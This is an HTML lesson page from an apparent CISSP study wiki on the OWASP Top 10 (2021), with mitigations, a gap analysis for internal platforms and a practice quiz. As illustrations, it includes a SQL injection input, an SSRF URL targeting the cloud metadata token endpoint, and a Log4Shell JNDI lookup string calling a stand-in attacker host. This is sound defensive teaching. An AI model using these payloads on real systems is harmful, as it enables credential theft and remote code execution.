@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>D6 L3: OWASP Top 10 (2021) | CISSP Wiki</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet" />
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    body{font-family:'Inter',sans-serif}
+    .callout-exam{border-left:4px solid #f59e0b;background:#fffbeb;color:#92400e;border-radius:.5rem;padding:1rem 1.25rem;margin:1rem 0}
+    .callout-exam .ct{font-weight:700;color:#b45309;display:block;margin-bottom:.4rem}
+    .callout-exam .ct::before{content:"⚡ "}
+    .callout-action{border-left:4px solid #10b981;background:#ecfdf5;color:#065f46;border-radius:.5rem;padding:1rem 1.25rem;margin:1rem 0}
+    .callout-action .ct{font-weight:700;color:#047857;display:block;margin-bottom:.4rem}
+    .callout-action .ct::before{content:"🚀 "}
+    .quiz-box{background:#f8fafc;border:1px solid #e2e8f0;border-radius:.5rem;padding:1.25rem;margin:.75rem 0}
+    .quiz-correct{background:#f0fdf4;border-left:3px solid #10b981;padding:.3rem .75rem;border-radius:.25rem;font-weight:600;color:#065f46;display:block;margin:.2rem 0}
+    .quiz-rationale{margin-top:.75rem;padding-top:.75rem;border-top:1px solid #e2e8f0;color:#475569;font-size:.85rem}
+    table{width:100%;border-collapse:collapse;margin:.75rem 0}
+    th{background:#1e293b;color:white;padding:.6rem 1rem;text-align:left;font-size:.8rem}
+    td{padding:.65rem 1rem;border-bottom:1px solid #e2e8f0;font-size:.875rem;vertical-align:top}
+    .section-card{background:white;border:1px solid #e2e8f0;border-radius:.75rem;padding:1.75rem;margin-bottom:1.25rem;box-shadow:0 1px 3px rgba(0,0,0,.05)}
+    .nav-btn{display:inline-flex;align-items:center;gap:.5rem;padding:.5rem 1rem;border-radius:.5rem;font-size:.875rem;font-weight:600;text-decoration:none}
+    .nav-prev{background:#f1f5f9;color:#475569}
+    .nav-link-sidebar{transition:background-color .15s ease,color .15s ease}
+    .nav-link-sidebar:hover{background-color:#1e293b;color:#e2e8f0}
+    .sidebar-nav::-webkit-scrollbar{width:4px}
+    .sidebar-nav::-webkit-scrollbar-thumb{background:#334155;border-radius:2px}
+    details summary{cursor:pointer;list-style:none}
+    details summary::-webkit-details-marker{display:none}
+    .chevron{display:inline-block;transition:transform .2s}
+    details[open] .chevron{transform:rotate(180deg)}
+    code{background:#1e293b;color:#e2e8f0;padding:.1rem .35rem;border-radius:.25rem;font-family:monospace;font-size:.85rem}
+  </style>
+</head>
+<body class="bg-slate-100 text-slate-800 flex min-h-screen">
+
+  <!-- SIDEBAR -->
+  <aside class="fixed top-0 left-0 h-screen flex flex-col z-30 overflow-hidden" style="width:260px;background-color:#0f172a;">
+    <div class="flex items-center gap-3 px-5 py-5 border-b border-slate-700">
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="w-8 h-8 text-teal-400 flex-shrink-0">
+        <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 00-1.032 0 11.209 11.209 0 01-7.877 3.08.75.75 0 00-.722.515A12.74 12.74 0 002.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 00.374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 00-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08z" clip-rule="evenodd"/>
+      </svg>
+      <div>
+        <p class="text-white font-bold text-lg leading-tight">CISSP Wiki</p>
+        <p class="text-slate-400 text-xs font-medium">Security Knowledge Base</p>
+      </div>
+    </div>
+    <nav class="flex-1 overflow-y-auto sidebar-nav px-3 py-4">
+      <a href="index.html" class="nav-link-sidebar flex items-center gap-2 px-3 py-2 rounded-lg text-slate-400 text-sm mb-2">← Master Index</a>
+      <a href="domain-6-security-assessment.html" class="nav-link-sidebar flex items-center gap-2 px-3 py-2 rounded-lg text-slate-400 text-sm mb-3">D6: Assessment Overview</a>
+      <div class="border-t border-slate-700 mb-3"></div>
+      <p class="text-amber-400 text-xs font-bold uppercase tracking-widest px-2 mb-2">D6: Assessment &amp; Testing · 5 Lessons · 12%</p>
+      <ul class="space-y-1">
+        <li><a href="d6-lesson-01-vulnerability-assessment.html" class="nav-link-sidebar flex items-center gap-2 px-3 py-2 rounded-lg text-slate-300 text-sm">01 Vulnerability Assessment</a></li>
+        <li><a href="d6-lesson-02-penetration-testing.html" class="nav-link-sidebar flex items-center gap-2 px-3 py-2 rounded-lg text-slate-300 text-sm">02 Penetration Testing</a></li>
+        <li><a href="d6-lesson-03-owasp-top10.html" class="flex items-center gap-2 px-3 py-2.5 rounded-lg text-white text-sm font-semibold" style="background-color:#92400e;">03 OWASP Top 10</a></li>
+        <li><a href="d6-lesson-04-security-testing.html" class="nav-link-sidebar flex items-center gap-2 px-3 py-2 rounded-lg text-slate-300 text-sm">04 SAST, DAST &amp; SCA</a></li>
+        <li><a href="d6-lesson-05-audit-compliance.html" class="nav-link-sidebar flex items-center gap-2 px-3 py-2 rounded-lg text-slate-300 text-sm">05 Audit &amp; SOC 2</a></li>
+      </ul>
+    </nav>
+  </aside>
+
+  <!-- MAIN -->
+  <main class="flex-1 min-h-screen" style="margin-left:260px;">
+    <div class="p-8 max-w-4xl">
+
+      <!-- Breadcrumb -->
+      <nav class="flex items-center gap-2 text-sm text-slate-500 mb-4">
+        <a href="index.html" class="hover:text-amber-600">Home</a>
+        <span>›</span>
+        <a href="domain-6-security-assessment.html" class="hover:text-amber-600">Domain 6</a>
+        <span>›</span>
+        <span class="text-slate-700 font-semibold">Lesson 3: OWASP Top 10</span>
+      </nav>
+
+      <!-- Header -->
+      <div class="rounded-2xl p-7 mb-7 text-white" style="background:linear-gradient(135deg,#451a03 0%,#92400e 60%,#b45309 100%);">
+        <p class="text-amber-300 text-sm font-semibold mb-1">Domain 6 · Lesson 3 of 5</p>
+        <h1 class="text-2xl font-extrabold mb-1">OWASP Top 10 (2021)</h1>
+        <p class="text-amber-200 font-medium">OWASP Top 10 Lỗ hổng Bảo mật Web</p>
+      </div>
+
+      <!-- Ranking change alert -->
+      <div class="bg-red-50 border border-red-300 rounded-xl p-4 mb-5">
+        <p class="font-bold text-red-700 text-sm">Key Change from 2017 — Exam Trap</p>
+        <p class="text-red-600 text-sm mt-1">A01 is NOW <strong>Broken Access Control</strong> (was #5 in 2017). Injection dropped to <strong>A03</strong> (was #1). Memorize the top 3: <strong>A01 Access Control → A02 Crypto → A03 Injection</strong>.</p>
+      </div>
+
+      <!-- Full OWASP Table -->
+      <div class="section-card">
+        <h2 class="text-lg font-bold text-slate-800 mb-3">OWASP Top 10 (2021) — Complete Table</h2>
+        <div class="overflow-x-auto">
+          <table>
+            <thead>
+              <tr>
+                <th style="width:6%">Rank</th>
+                <th style="width:20%">Name</th>
+                <th style="width:25%">Description</th>
+                <th style="width:24%">TS Risk</th>
+                <th style="width:25%">Mitigation</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><span class="inline-block bg-red-600 text-white text-xs font-bold px-2 py-0.5 rounded">A01</span></td>
+                <td class="font-semibold">Broken Access Control</td>
+                <td class="text-xs">Vertical/horizontal privilege escalation — user accesses another user's data or admin functions</td>
+                <td class="text-xs text-red-700">Per-lender token bypass in Platform C — Partner A token accessing Partner D data</td>
+                <td class="text-xs">ABAC on every resource query; server-side enforcement; never trust client-supplied resource IDs</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-red-600 text-white text-xs font-bold px-2 py-0.5 rounded">A02</span></td>
+                <td class="font-semibold">Cryptographic Failures</td>
+                <td class="text-xs">Missing/weak encryption, deprecated algorithms (MD5, SHA-1, DES), unencrypted PII</td>
+                <td class="text-xs text-red-700">Platform A legacy unencrypted PII (caused production shutdown incident)</td>
+                <td class="text-xs">AES-256-CTR; TLS 1.3; never SHA-1/MD5 for security; audit column-level encryption</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-orange-500 text-white text-xs font-bold px-2 py-0.5 rounded">A03</span></td>
+                <td class="font-semibold">Injection</td>
+                <td class="text-xs">SQL, NoSQL, OS command, LDAP injection — untrusted data sent to an interpreter</td>
+                <td class="text-xs text-orange-700">Legacy Platform A Java JDBC — potential string concatenation queries</td>
+                <td class="text-xs">Parameterized queries; prepared statements; input validation at API boundary</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-orange-500 text-white text-xs font-bold px-2 py-0.5 rounded">A04</span></td>
+                <td class="font-semibold">Insecure Design</td>
+                <td class="text-xs">Missing threat modeling; no security requirements in design phase — security as afterthought</td>
+                <td class="text-xs text-orange-700">New features (Partner C Telco APIs) without security review</td>
+                <td class="text-xs">STRIDE for each integration; security requirements in sprint definition of done</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-yellow-500 text-white text-xs font-bold px-2 py-0.5 rounded">A05</span></td>
+                <td class="font-semibold">Security Misconfiguration</td>
+                <td class="text-xs">Default creds, debug endpoints in prod, verbose errors, open cloud storage (S3/GCS buckets)</td>
+                <td class="text-xs text-yellow-700">Kubernetes misconfiguration, open GCS buckets, debug endpoints left on</td>
+                <td class="text-xs">Hardened defaults; IaC scanning; Pod Security Standards; no debug endpoints in prod</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-yellow-500 text-white text-xs font-bold px-2 py-0.5 rounded">A06</span></td>
+                <td class="font-semibold">Vulnerable Components</td>
+                <td class="text-xs">Log4Shell, CVEs in Go modules, NPM packages — using libraries with known exploits</td>
+                <td class="text-xs text-yellow-700">Platform A uses Java (Log4j?); Go modules need regular audit</td>
+                <td class="text-xs">govulncheck; Dependabot; Trivy; patch Critical within 48hrs</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-yellow-500 text-white text-xs font-bold px-2 py-0.5 rounded">A07</span></td>
+                <td class="font-semibold">Auth Failures</td>
+                <td class="text-xs">Brute force, credential stuffing, no MFA, session fixation, weak token handling</td>
+                <td class="text-xs text-yellow-700">OTP brute force if rate limit bypassed; weak JWT validation</td>
+                <td class="text-xs">5/hr OTP rate limit; anti-enumeration; short JWT expiry; alg=RS256 only</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-blue-500 text-white text-xs font-bold px-2 py-0.5 rounded">A08</span></td>
+                <td class="font-semibold">Data Integrity Failures</td>
+                <td class="text-xs">Unsigned software updates, insecure deserialization, CI/CD pipeline attacks</td>
+                <td class="text-xs text-blue-700">Unsigned Docker images; ArgoCD pipeline as attack surface</td>
+                <td class="text-xs">cosign image signing; digest pinning; Vault for CI secrets; signed git commits</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-blue-500 text-white text-xs font-bold px-2 py-0.5 rounded">A09</span></td>
+                <td class="font-semibold">Logging Failures</td>
+                <td class="text-xs">No audit trail, no SIEM alerts, blind to active attacks — cannot detect or investigate</td>
+                <td class="text-xs text-blue-700">Datadog alerts not complete for all critical auth/error events</td>
+                <td class="text-xs">Full audit trail; Datadog alerts on auth failure rate; Kafka consumer lag monitoring</td>
+              </tr>
+              <tr>
+                <td><span class="inline-block bg-slate-500 text-white text-xs font-bold px-2 py-0.5 rounded">A10</span></td>
+                <td class="font-semibold">SSRF</td>
+                <td class="text-xs">Server fetches attacker-controlled URL — reaches internal services or cloud metadata endpoint</td>
+                <td class="text-xs text-slate-700">Webhook/URL preview features in Platform C that fetch user-supplied URLs</td>
+                <td class="text-xs">Allowlist external domains; block 169.254.x.x, 10.x.x.x, 172.16.x.x, 192.168.x.x</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- Deep dive: Injection -->
+      <div class="section-card">
+        <h2 class="text-lg font-bold text-slate-800 mb-3">A03 Injection — Parameterized Queries vs Sanitization</h2>
+        <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+          <div class="bg-red-50 border border-red-200 rounded-lg p-4">
+            <p class="font-bold text-red-700 text-sm mb-2">Vulnerable — String Concatenation</p>
+            <div class="bg-slate-900 rounded p-3 font-mono text-xs text-green-400 mb-2">
+              query = "SELECT * FROM loans WHERE id = " + userInput
+            </div>
+            <p class="text-xs text-slate-600">If userInput = "1 OR 1=1", returns all records. Classic SQL injection.</p>
+          </div>
+          <div class="bg-green-50 border border-green-200 rounded-lg p-4">
+            <p class="font-bold text-green-700 text-sm mb-2">Secure — Parameterized Query</p>
+            <div class="bg-slate-900 rounded p-3 font-mono text-xs text-green-400 mb-2">
+              db.Query("SELECT * FROM loans WHERE id = ?", userInput)
+            </div>
+            <p class="text-xs text-slate-600">userInput is treated as data, not SQL. Injection impossible regardless of input value.</p>
+          </div>
+        </div>
+        <div class="bg-amber-50 border border-amber-200 rounded-lg p-3 mt-3">
+          <p class="text-sm text-amber-800"><strong>Input sanitization alone is NOT sufficient</strong> — sanitization can be bypassed with clever encoding. Parameterized queries are the correct primary defense. Sanitization can be an additional layer but not the sole control.</p>
+        </div>
+      </div>
+
+      <!-- SSRF -->
+      <div class="section-card">
+        <h2 class="text-lg font-bold text-slate-800 mb-3">A10 SSRF — What Internal Resources Can an Attacker Reach?</h2>
+        <p class="text-sm text-slate-600 mb-3">SSRF: an attacker tricks the server into making HTTP requests to URLs they control. The server acts as a proxy to internal resources the attacker can't reach directly.</p>
+        <div class="grid grid-cols-1 md:grid-cols-2 gap-3">
+          <div class="bg-red-50 border border-red-200 rounded-lg p-3">
+            <p class="text-xs font-bold text-red-700 mb-2">Dangerous Internal Targets</p>
+            <ul class="text-xs text-slate-600 space-y-1">
+              <li>• <code class="text-xs">169.254.169.254</code> — GCP/AWS metadata service (IAM credentials)</li>
+              <li>• <code class="text-xs">10.x.x.x / 172.16.x.x / 192.168.x.x</code> — RFC 1918 internal networks</li>
+              <li>• Internal APIs not exposed to internet</li>
+              <li>• Kubernetes API server</li>
+              <li>• Redis, Memcached without auth</li>
+            </ul>
+          </div>
+          <div class="bg-green-50 border border-green-200 rounded-lg p-3">
+            <p class="text-xs font-bold text-green-700 mb-2">Defense</p>
+            <ul class="text-xs text-slate-600 space-y-1">
+              <li>• Allowlist: only permit URLs from approved external domains</li>
+              <li>• Block private IP ranges in HTTP client</li>
+              <li>• Resolve DNS and verify IP before fetching</li>
+              <li>• CloudFlare WAF does NOT prevent SSRF (request comes from server side)</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+
+      <div class="section-card">
+        <h2 class="text-lg font-bold text-slate-800 mb-3">Key Terms</h2>
+        <div class="flex flex-wrap gap-2">
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">Broken Access Control</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">SQL Injection</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">SSRF</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">Insecure Design</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">Security Misconfiguration</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">Vulnerable Components</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">OWASP</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">Parameterized Query</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">Horizontal Privilege Escalation</span>
+          <span class="bg-slate-100 text-slate-700 text-xs font-medium px-3 py-1 rounded-full">Vertical Privilege Escalation</span>
+        </div>
+      </div>
+
+      <!-- EXAM TIPS -->
+      <div class="callout-exam">
+        <span class="ct">Exam Tips</span>
+        <ol class="list-decimal list-inside space-y-2 text-sm">
+          <li>OWASP #1 (2021) = Broken Access Control — NOT Injection. Injection is #3. This ranking change is a common exam trap.</li>
+          <li>SSRF: server makes request on attacker's behalf — can reach internal services (metadata at 169.254.169.254). CloudFlare WAF does NOT block SSRF.</li>
+          <li>Parameterized queries prevent SQL injection; input sanitization alone is NOT sufficient as the primary defense.</li>
+          <li>A06 Vulnerable Components = supply chain risk — your code is safe but your dependency isn't. govulncheck catches known CVEs; zero-days in dependencies are undetectable by scanners.</li>
+          <li>A08 Data Integrity Failures = unsigned software updates can install malware. Includes CI/CD pipeline attacks (SolarWinds attack pattern).</li>
+        </ol>
+      </div>
+
+      <!-- WORK APPLICATION -->
+      <div class="callout-action">
+        <span class="ct">Work Application — Platform C OWASP Top 10 Gap Analysis</span>
+        <div class="text-sm space-y-1.5">
+          <p><strong>A01:</strong> Per-lender ABAC validation on every DB query ✓ — but are there automated integration tests proving Partner A cannot see Partner D records? (GAP: write cross-tenant isolation test)</p>
+          <p><strong>A02:</strong> AES-256-CTR in Platform C ✓ — Platform A legacy: column-level encryption audit NEEDED urgently after PII incident</p>
+          <p><strong>A03:</strong> database/sql parameterized queries in Go ✓ — Platform A Java: manual code review of all JDBC calls NEEDED</p>
+          <p><strong>A04:</strong> STRIDE for new integrations? Partner D done — Partner C Telco APIs: security requirements not yet reviewed (GAP)</p>
+          <p><strong>A05:</strong> Pod Security Standards on Platform C namespace? (CHECK — verify Kubernetes PSA enforced)</p>
+          <p><strong>A06:</strong> govulncheck in CI ✓ — Platform A Java Log4j audit NEEDED; Dependabot for NPM frontend?</p>
+          <p><strong>A07:</strong> OTP 5/hr rate limit ✓ anti-enumeration ✓ — JWT alg hardcoded RS256? (VERIFY)</p>
+          <p><strong>A08:</strong> Trivy image scan ✓ — cosign signing? (CHECK — not confirmed)</p>
+          <p><strong>A09:</strong> Datadog alerts for all critical auth events? (AUDIT — define the alert checklist)</p>
+          <p><strong>A10:</strong> Webhook/URL preview features in Platform C? If yes: SSRF validation REQUIRED (REVIEW)</p>
+        </div>
+      </div>
+
+      <!-- QUIZ -->
+      <h2 class="text-lg font-bold text-slate-800 mt-8 mb-3">Practice Quiz</h2>
+
+      <div class="quiz-box">
+        <p class="font-semibold text-slate-800 text-sm mb-3">Q1. What is the #1 ranking in the OWASP Top 10 2021, and what was it in 2017?</p>
+        <details>
+          <summary class="flex items-center gap-2 text-sm font-semibold text-amber-700 cursor-pointer"><span class="chevron">▼</span> Reveal Answer</summary>
+          <div class="mt-3">
+            <span class="quiz-correct">2021 #1 = Broken Access Control (A01). In 2017, Broken Access Control was #5. Injection, which was #1 in 2017, dropped to #3 in 2021.</span>
+            <div class="quiz-rationale">This ranking change is a high-priority exam topic. The CISSP exam uses the 2021 OWASP Top 10. Broken Access Control moved to #1 because it appears in 94% of applications tested (most prevalent) and has severe business impact — unauthorized access to other users' data, admin functions, or cross-tenant data. Know the top 3: A01 Broken Access Control, A02 Cryptographic Failures, A03 Injection.</div>
+          </div>
+        </details>
+      </div>
+
+      <div class="quiz-box">
+        <p class="font-semibold text-slate-800 text-sm mb-3">Q2. Why are parameterized queries more effective than input sanitization for preventing SQL injection?</p>
+        <details>
+          <summary class="flex items-center gap-2 text-sm font-semibold text-amber-700 cursor-pointer"><span class="chevron">▼</span> Reveal Answer</summary>
+          <div class="mt-3">
+            <span class="quiz-correct">Parameterized queries structurally separate SQL code from data — user input is never parsed as SQL regardless of what it contains. Input sanitization attempts to filter out dangerous characters but can be bypassed through encoding tricks, alternative character sets, or edge cases not anticipated by the filter.</span>
+            <div class="quiz-rationale">SQL injection is fundamentally about the database interpreter treating user data as code. Parameterized queries solve this at the structural level — the database receives the query structure and the data separately, so "1 OR 1=1" is treated as the literal string "1 OR 1=1", not SQL to execute. Sanitization is playing whack-a-mole with malicious input patterns. It can complement parameterized queries but should never be the primary defense.</div>
+          </div>
+        </details>
+      </div>
+
+      <div class="quiz-box">
+        <p class="font-semibold text-slate-800 text-sm mb-3">Q3. An Platform C feature allows admins to configure a webhook URL. An attacker configures it to <code style="background:#1e293b;color:#e2e8f0;padding:.1rem .3rem;border-radius:.25rem;font-size:.85rem;">http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token</code>. What attack is this and what can the attacker obtain?</p>
+        <details>
+          <summary class="flex items-center gap-2 text-sm font-semibold text-amber-700 cursor-pointer"><span class="chevron">▼</span> Reveal Answer</summary>
+          <div class="mt-3">
+            <span class="quiz-correct">SSRF (Server-Side Request Forgery). The attacker obtains the GCP service account's OAuth access token from the instance metadata service — this token can be used to make authenticated API calls to GCP services with the permissions of the compromised service account (potentially full GCS, BigQuery, or GKE access).</span>
+            <div class="quiz-rationale">169.254.169.254 is the link-local metadata endpoint in AWS, GCP, and Azure. It returns credentials, project IDs, and other sensitive configuration for the cloud instance. SSRF to this endpoint is one of the most impactful cloud attacks — it effectively gives the attacker the cloud credentials of the server. Defense: validate and allowlist URLs before fetching; block private IP ranges including 169.254.0.0/16 in the HTTP client configuration.</div>
+          </div>
+        </details>
+      </div>
+
+      <div class="quiz-box">
+        <p class="font-semibold text-slate-800 text-sm mb-3">Q4. Platform A legacy Java service uses Log4j 2.14.0. What OWASP category applies, and what must be done?</p>
+        <details>
+          <summary class="flex items-center gap-2 text-sm font-semibold text-amber-700 cursor-pointer"><span class="chevron">▼</span> Reveal Answer</summary>
+          <div class="mt-3">
+            <span class="quiz-correct">A06 Vulnerable and Outdated Components. Log4j 2.14.0 contains Log4Shell (CVE-2021-44228, CVSS 10.0 Critical). This must be remediated within 24–48 hours — upgrade to Log4j 2.17.1+ or replace with Logback/SLF4J. This is a Critical emergency, not a sprint backlog item.</span>
+            <div class="quiz-rationale">Log4Shell was discoverable by any internet-connected system using a single malicious lookup like "${jndi:ldap://attacker.com/a}". Log4j 2.14.0 is vulnerable. The remediation: upgrade to 2.17.1+ (or 2.12.4 for Java 7). If upgrade takes time, apply the workaround: set LOG4J_FORMAT_MSG_NO_LOOKUPS=true. For Platform A: this is a CVSS 10 finding, triggering immediate incident response, not a routine patch. Consider taking Platform A offline if it's internet-facing until patched.</div>
+          </div>
+        </details>
+      </div>
+
+      <div class="quiz-box">
+        <p class="font-semibold text-slate-800 text-sm mb-3">Q5. A Partner E customer changes their loan application URL from /api/loans/12345 to /api/loans/12346 and gets another customer's data. Which OWASP category is this, and is it horizontal or vertical privilege escalation?</p>
+        <details>
+          <summary class="flex items-center gap-2 text-sm font-semibold text-amber-700 cursor-pointer"><span class="chevron">▼</span> Reveal Answer</summary>
+          <div class="mt-3">
+            <span class="quiz-correct">A01 Broken Access Control. This is horizontal privilege escalation — the customer stays at the same privilege level (customer) but accesses another customer's data by manipulating a resource identifier (IDOR — Insecure Direct Object Reference).</span>
+            <div class="quiz-rationale">Horizontal = same role, different user's data (customer accessing another customer's loan). Vertical = lower role accessing higher privilege functions (customer accessing admin endpoints). Both are A01. The fix: server-side authorization check on every resource access — "does this authenticated user own loan 12346?" Never trust client-supplied resource IDs without a server-side ownership/authorization check. This is ABAC enforcement at the row level.</div>
+          </div>
+        </details>
+      </div>
+
+      <!-- Nav -->
+      <div class="flex justify-between items-center mt-10">
+        <a href="d6-lesson-02-penetration-testing.html" class="nav-btn nav-prev">← Lesson 2: Pen Testing</a>
+        <a href="d6-lesson-04-security-testing.html" class="nav-btn" style="background:#d97706;color:white;">Lesson 4: SAST, DAST &amp; SCA →</a>
+      </div>
+
+    </div>
+  </main>
+</body>
+</html>
